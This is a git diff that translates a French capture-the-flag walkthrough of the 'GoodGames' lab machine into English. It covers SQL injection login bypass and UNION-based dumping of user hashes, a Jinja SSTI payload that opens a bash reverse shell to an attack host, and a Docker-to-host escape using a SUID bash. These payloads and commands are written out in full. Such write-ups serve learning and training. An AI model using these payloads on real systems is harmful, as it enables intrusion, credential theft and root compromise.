@@ -36,21 +36,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (1304).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1305).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.130 -oG allPorts
@@ -58,15 +58,15 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.130 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1306).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (80)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (80)
 
 <figure><img src="../../../.gitbook/assets/image (1307).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p80 10.10.11.130 -oN targeted
@@ -74,15 +74,15 @@ nmap -sCV -p80 10.10.11.130 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (1309).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names into IP addresses via DNS, we insert the domain name associated with its IP address into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (1310).png" alt="" width="563"><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1311).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche de répertoires :**
+**Directory search:**
 
-Nous utilisons Gobuster pour rechercher des répertoires sur le site:
+We use Gobuster to search directories on the site:
 
 ```bash
 gobuster dir -u http://GoodGames.htb -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100 --exclude-length 9265
@@ -96,13 +96,13 @@ on trouve un repertoire signup
 
 ## Vulnerability Sql Injection:
 
-En utilisant **Burp Suite**, on peut intercepter la requête nous permettant de tester l'injection SQL.
+Using **Burp Suite**, we can intercept the request allowing us to test SQL injection.
 
 <figure><img src="../../../.gitbook/assets/image (1316).png" alt=""><figcaption></figcaption></figure>
 
 ### Injection SQL de Base:
 
-Pour contourner l'authentification avec une injection simple, on utilise :
+To bypass authentication with a simple injection, we use:
 
 ```bash
 admin ' or 1=1-- -
@@ -110,25 +110,25 @@ admin ' or 1=1-- -
 
 <figure><img src="../../../.gitbook/assets/image (1317).png" alt=""><figcaption></figcaption></figure>
 
-Ce type d'injection force la condition à être toujours vraie (`1=1`), permettant l'accès au panneau admin en contournant les contrôles d'identification.
+This type of injection forces the condition to always be true (`1=1`), allowing access to the admin panel bypassing credential checks.
 
 <figure><img src="../../../.gitbook/assets/image (1318).png" alt=""><figcaption></figcaption></figure>
 
-### Injection basée sur l'UNION
+### UNION-based injection
 
-Avec une injection **Union-Based SQL**, on essaie de déterminer le nombre de colonnes pour structurer les requêtes de manière compatible avec la base de données. Exemple :
+With a **Union-Based SQL** injection, we try to determine the number of columns to structure the queries in a way compatible with the database. Example:
 
 ```bash
 admin' union select 1,2,3,4-- -
 ```
 
-Le serveur retourne une réponse indiquant un "login successful," montrant qu'il y a 4 colonnes.
+The server returns a response indicating a "login successful," showing that there are 4 columns.
 
 <figure><img src="../../../.gitbook/assets/image (1323).png" alt=""><figcaption></figcaption></figure>
 
-#### Lister les Bases de Données
+#### List Databases
 
-Pour lister le nom de la base de données actuelle, on utilise :
+To list the name of the current database, we use:
 
 ```bash
 admin' union select 1,2,3,database()-- -&password=admin
@@ -136,7 +136,7 @@ admin' union select 1,2,3,database()-- -&password=admin
 
 <figure><img src="../../../.gitbook/assets/image (1325).png" alt=""><figcaption></figcaption></figure>
 
-Ensuite, pour obtenir toutes les bases de données disponibles :
+Then, to get all available databases:
 
 {% code overflow="wrap" %}
 ```sql
@@ -144,13 +144,13 @@ admin' union select 1,2,3,group_concat(schema_name) from information_schema.sche
 ```
 {% endcode %}
 
-Résultat : `information_schema`, `main`
+Result: `information_schema`, `main`
 
 <figure><img src="../../../.gitbook/assets/image (1326).png" alt=""><figcaption></figcaption></figure>
 
 #### Lister les Tables
 
-Après avoir identifié la base `main`, on liste les tables de cette base pour explorer les structures stockées :
+After identifying the `main` database, we list the tables in this database to explore the stored structures:
 
 {% code overflow="wrap" %}
 ```sql
@@ -158,13 +158,13 @@ admin' union select 1,2,3,group_concat(table_name) from information_schema.table
 ```
 {% endcode %}
 
-Tables trouvées : `blog`, `blog_comments`, `users`.
+Tables found: `blog`, `blog_comments`, `users`.
 
 <figure><img src="../../../.gitbook/assets/image (1327).png" alt=""><figcaption></figcaption></figure>
 
 Lister les Colonnes d'une Table
 
-Pour la table `users`, on liste les colonnes disponibles :
+For the `users` table, we list the available columns:
 
 {% code overflow="wrap" %}
 ```sql
@@ -172,13 +172,13 @@ admin' union select 1,2,3,group_concat(column_name) from information_schema.colu
 ```
 {% endcode %}
 
-Colonnes trouvées : `email`, `id`, `name`, `password`.
+Columns found: `email`, `id`, `name`, `password`.
 
 <figure><img src="../../../.gitbook/assets/image (1328).png" alt=""><figcaption></figcaption></figure>
 
-#### Extraction des Données Utilisateur
+#### Extraction of User Data
 
-On extrait ensuite les données de la table `users` :
+We then extract the data from the `users` table:
 
 {% code overflow="wrap" %}
 ```sql
@@ -194,9 +194,9 @@ PASSWORD (hash): `2b22337f218b2d82dfc3b6f77e7cb8ec`
 
 <figure><img src="../../../.gitbook/assets/image (1329).png" alt=""><figcaption></figcaption></figure>
 
-### Décryptage du Mot de Passe
+### Password Decryption
 
-On peut utiliser **CrackStation** pour décrypter le hash MD5 obtenu et récupérer le mot de passe en clair.
+You can use **CrackStation** to decrypt the MD5 hash obtained and recover the password in clear text.
 
 {% embed url="https://crackstation.net/" %}
 
@@ -204,25 +204,25 @@ On peut utiliser **CrackStation** pour décrypter le hash MD5 obtenu et récupé
 
 ## Vulnerability SSTI:
 
-### Accès à un Sous-domaine
+### Access to a Subdomain
 
-Pour accéder à un sous-domaine admin découvert, ajoute-le dans le fichier `/etc/hosts`.
+To access a discovered admin subdomain, add it to the `/etc/hosts` file.
 
 <figure><img src="../../../.gitbook/assets/image (1319).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1320).png" alt=""><figcaption></figcaption></figure>
 
-Enfin, avec les identifiants **admin**, on peut s’authentifier sur ce sous-domaine.
+Finally, with the **admin** credentials, you can authenticate on this subdomain.
 
 `admin:superadministrator`
 
 <figure><img src="../../../.gitbook/assets/image (1331).png" alt=""><figcaption></figcaption></figure>
 
-Dans le sous-domaine, vous trouverez un onglet **Settings** où vous pouvez modifier les informations de l'utilisateur admin (nom complet, date de naissance et téléphone).
+In the subdomain you will find a **Settings** tab where you can edit the admin user information (full name, date of birth and phone).
 
 <figure><img src="../../../.gitbook/assets/image (1294).png" alt=""><figcaption></figcaption></figure>
 
-Si, dans le formulaire "nom complet", vous tentez d'exécuter une attaque SSTI, le serveur est vulnérable. Pour tester cela avec les `{{ }}`, essayons de voir s'il interprète le calcul :
+If in the "full name" form you attempt to execute an SSTI attack, the server is vulnerable. To test this with `{{ }}`, let's try to see if it interprets the calculation:
 
 ```python
 {{1+1}}
@@ -230,23 +230,23 @@ Si, dans le formulaire "nom complet", vous tentez d'exécuter une attaque SSTI, 
 
 <figure><img src="../../../.gitbook/assets/image (1295).png" alt=""><figcaption></figcaption></figure>
 
-Ensuite, nous allons exécuter des commandes (par exemple, `id`) :
+Next, we'll run commands (for example, `id`):
 
 ```python
 {{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
 ```
 
-On découvre qu'il est dans le groupe `root`.
+We discover that he is in the `root` group.
 
 <figure><img src="../../../.gitbook/assets/{618B071D-718C-41A7-A0D3-215BFB9B750B}.png" alt=""><figcaption></figcaption></figure>
 
-Nous allons réaliser un reverse shell pour accéder au serveur
+We will create a reverse shell to access the server
 
 ```python
 {{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('bash -c "bash -i >& /dev/tcp/10.10.14.5/443 0>&1"').read() }}
 ```
 
-Nous nous mettons en écoute sur le port 443 sur notre machine d'attaque :
+We listen to port 443 on our attack machine:
 
 ```bash
 nc -nlvp 443
@@ -260,7 +260,7 @@ nc -nlvp 443
 
 ## Privilege Escalation :
 
-Une fois que vous avez accès au serveur Linux, voici les commandes à effectuer pour le traitement dans le terminal :
+Once you have access to the Linux server, here are the commands to perform for processing in the terminal:
 
 ```bash
 script /dev/null -c bash
@@ -273,22 +273,22 @@ export SHELL=bash
 stty rows 44 columns 184
 ```
 
-Cela permettra de travailler de manière beaucoup plus efficace et surtout plus confortable.
+This will allow you to work much more efficiently and, above all, more comfortably.
 
 ### Docker Escape:
 
-Nous observons que l’adresse IP n'est pas celle de la machine (IP machine : 10.10.11.130 ; IP conteneur Docker : 172.19.0.2).
+We observe that the IP address is not that of the machine (machine IP: 10.10.11.130; Docker container IP: 172.19.0.2).
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1298).png" alt=""><figcaption></figcaption></figure></div>
 
-Nous allons scanner les ports de manière manuelle, puisque `nmap` n'est pas installé sur la passerelle (172.19.0.1) :
+We will scan the ports manually, since `nmap` is not installed on the gateway (172.19.0.1):
 
 ```bash
 for PORT in {0..1000}; do timeout 1 bash -c "</dev/tcp/172.19.0.1/$PORT
 &>/dev/null" 2>/dev/null && echo "port $PORT is open"; done
 ```
 
-Nous observons que le port 22 est ouvert (en interne), donc nous pouvons nous connecter par SSH.
+We observe that port 22 is open (internally), so we can connect via SSH.
 
 ```bash
 for PORT in {0..1000}; do timeout 1 bash -c "</dev/tcp/172.19.0.1/$PORT&>/dev/null" 2>/dev/null && echo "port $PORT is open"; done
@@ -296,13 +296,13 @@ for PORT in {0..1000}; do timeout 1 bash -c "</dev/tcp/172.19.0.1/$PORT&>/dev/nu
 
 <figure><img src="../../../.gitbook/assets/image (1299).png" alt=""><figcaption></figcaption></figure>
 
-Si nous essayons de nous connecter avec le compte root en utilisant le mot de passe `superadministrator`, nous ne pouvons pas nous connecter, mais avec `augustus`, nous réussissons à obtenir un shell.
+If we try to log in with the root account using the password `superadministrator` we cannot log in, but with `augustus` we manage to get a shell.
 
 <figure><img src="../../../.gitbook/assets/image (1300).png" alt=""><figcaption></figcaption></figure>
 
-### Bash SUID depuis le Docker
+### Bash SUID from Docker
 
-Puisque dans le conteneur Docker, nous sommes root, nous allons copier le binaire bash depuis le host normal de la machine dans le répertoire home de `augustus` :
+Since in the Docker container, we are root, we will copy the bash binary from the normal host of the machine into the home directory of `augustus`:
 
 ```
 cp /bin/bash .
@@ -310,14 +310,14 @@ cp /bin/bash .
 
 <figure><img src="../../../.gitbook/assets/image (1301).png" alt="" width="556"><figcaption></figcaption></figure>
 
-Depuis le root du Docker, nous allons autoriser le groupe root pour ce fichier bash et les permissions SUID afin qu'il s'exécute comme root :
+From Docker root, we will authorize the root group for this bash file and SUID permissions so that it runs as root:
 
 ```bash
 chown root:root bash
 chmod 4777 bash
 ```
 
-Nous retournons sur le SSH et nous voyons :
+We return to the SSH and we see:
 
 `-rwsrwxrwx 1 root root 1234376 Oct 28 11:35 bash`
 
